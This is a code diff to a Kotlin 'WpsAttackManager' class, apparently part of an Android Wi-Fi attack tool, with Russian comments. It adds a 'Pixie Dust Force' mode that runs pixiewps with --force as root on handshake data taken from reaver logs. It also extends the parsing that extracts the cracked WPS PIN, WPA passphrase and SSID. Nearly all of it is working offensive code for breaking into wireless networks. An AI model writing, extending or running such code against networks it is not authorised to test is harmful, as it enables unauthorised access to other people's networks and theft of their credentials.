@@ -7,6 +7,12 @@ import com.example.ToolLocation
 import kotlinx.coroutines.Dispatchers
 import kotlinx.coroutines.withContext
 
+/** Вариант атаки Pixie Dust: обычный (`reaver -K 1`) или force (`pixiewps --force`). */
+enum class PixieAttackMode(val label: String) {
+  DUST("Pixie Dust"),
+  FORCE("Pixie Dust Force"),
+}
+
 /** WPS-точка доступа из wyда `wash`. */
 data class WpsAccessPoint(
   val bssid: String,
@@ -85,7 +91,10 @@ class WpsAttackManager(
       Regex("""WPA[\s-]*PSK\s*[:=]\s*(\S+)""", RegexOption.IGNORE_CASE),
       Regex("""network\s*key\s*[:=]\s*['"]([^'"]+)['"]""", RegexOption.IGNORE_CASE),
     )
-    private val SSID_REGEX = Regex("""(?:AP\s*SSID|SSID)\s*[:=]\s*['"]([^'"]*)['"]""", RegexOption.IGNORE_CASE)
+    private val SSID_REGEXES = listOf(
+      Regex("""(?:AP\s*SSID|SSID)\s*[:=]\s*['"]([^'"]*)['"]""", RegexOption.IGNORE_CASE),
+      Regex("""(?:AP\s*SSID|SSID)\s*[:=]\s*(\S.*)$""", setOf(RegexOption.IGNORE_CASE, RegexOption.MULTILINE)),
+    )
   }
 
   suspend fun resolveTools(): WpsToolSet = withContext(Dispatchers.IO) {
@@ -171,6 +180,7 @@ class WpsAttackManager(
     bssid: String,
     channel: Int?,
     timeoutSeconds: Int = 150,
+    mode: PixieAttackMode = PixieAttackMode.DUST,
     ignoreLocks: Boolean = false,
     logger: DiagnosticLogger? = null,
     onLine: (String) -> Unit = {},
@@ -274,6 +284,21 @@ class WpsAttackManager(
 
     // Резервный офлайн-расчёт: reaver -vvv печатает аргументы для pixiewps.
     val handshake = parsePixiewpsCommand(raw)
+    if (handshake != null && mode == PixieAttackMode.FORCE) {
+      val forced = runPixiewpsForce(handshake, tools, onLine, logger)
+      if (forced?.pin != null) {
+        return@withContext PixieAttackResult(
+          success = true,
+          pin = forced.pin,
+          psk = forced.psk,
+          ssid = forced.ssid,
+          message = "PIN найден pixiewps --force за ${(System.currentTimeMillis() - started) / 1000} с.",
+          rawOutput = raw,
+          engine = "pixiewps --force",
+          elapsedMs = System.currentTimeMillis() - started,
+        )
+      }
+    }
     if (handshake != null) {
       onLine("[native] Данные рукопожатия найдены в логе reaver, запуск встроенного движка pixiewps")
       val outcome = try {
@@ -310,7 +335,7 @@ class WpsAttackManager(
       pin = null,
       psk = parsed.psk,
       ssid = parsed.ssid,
-      message = failure,
+      message = if (mode == PixieAttackMode.FORCE && !failure.isEmpty()) "$failure Режим force тоже не дал PIN." else failure,
       rawOutput = raw,
       engine = "reaver",
       elapsedMs = System.currentTimeMillis() - started,
@@ -348,6 +373,48 @@ class WpsAttackManager(
     return result.distinctBy { it.bssid }
   }
 
+  private data class ForceRun(val pin: String?, val psk: String?, val ssid: String?)
+
+  /**
+   * Полный перебор даты: `pixiewps ... --mode 3 --force` по данным из лога reaver.
+   * Возвращает null, если бинарник pixiewps недоступен.
+   */
+  private suspend fun runPixiewpsForce(
+    handshake: WpsHandshake,
+    tools: WpsToolSet,
+    onLine: (String) -> Unit,
+    logger: DiagnosticLogger?,
+    timeoutSeconds: Int = 180,
+  ): ForceRun? {
+    val pixiewps = tools.pixiewps
+    if (!tools.hasPixiewps || pixiewps == null) {
+      onLine("[force] pixiewps не найден: ${tools.pixiewpsDetail}")
+      return null
+    }
+    val args = buildString {
+      append("-e ${handshake.pkeHex} -n ${handshake.eNonceHex}")
+      append(" -s ${handshake.eHash1Hex} -z ${handshake.eHash2Hex}")
+      val authKey = handshake.authKeyHex
+      if (!authKey.isNullOrBlank()) {
+        append(" -a $authKey")
+      } else {
+        append(" -r ${handshake.pkrHex} -m ${handshake.rNonceHex} -b ${handshake.bssidHex}")
+      }
+      handshake.m5EncHex?.let { append(" -5 $it") }
+      handshake.m7EncHex?.let { append(" -7 $it") }
+      append(" --mode 3 --force")
+    }
+    val cmd = pixiewps.formatInvocation(args, timeoutSeconds = timeoutSeconds)
+    logger?.logBefore("Запуск pixiewps --force: $cmd")
+    onLine("$ $cmd")
+    val res = shellExecutor.executeRoot(cmd, timeoutMs = timeoutSeconds * 1000L + 5_000L)
+    logger?.logAfter(res, stepLabel = "WPS: Pixie Dust Force")
+    val raw = listOf(res.stdout, res.stderr).filter { it.isNotBlank() }.joinToString("\n")
+    raw.lineSequence().filter { it.isNotBlank() }.forEach(onLine)
+    val parsed = parseReaverOutput(raw)
+    return ForceRun(parsed.pin, parsed.psk, parsed.ssid)
+  }
+
   data class ParsedReaverOutput(val pin: String?, val psk: String?, val ssid: String?)
 
   fun parseReaverOutput(output: String): ParsedReaverOutput {
@@ -359,7 +426,10 @@ class WpsAttackManager(
       .mapNotNull { it.find(output)?.groupValues?.getOrNull(1) }
       .map { it.trim() }
       .firstOrNull { it.isNotEmpty() }
-    val ssid = SSID_REGEX.find(output)?.groupValues?.getOrNull(1)
+    val ssid = SSID_REGEXES.asSequence()
+      .mapNotNull { it.find(output)?.groupValues?.getOrNull(1) }
+      .map { it.trim() }
+      .firstOrNull { it.isNotEmpty() }
     return ParsedReaverOutput(pin, psk, ssid)
   }
 
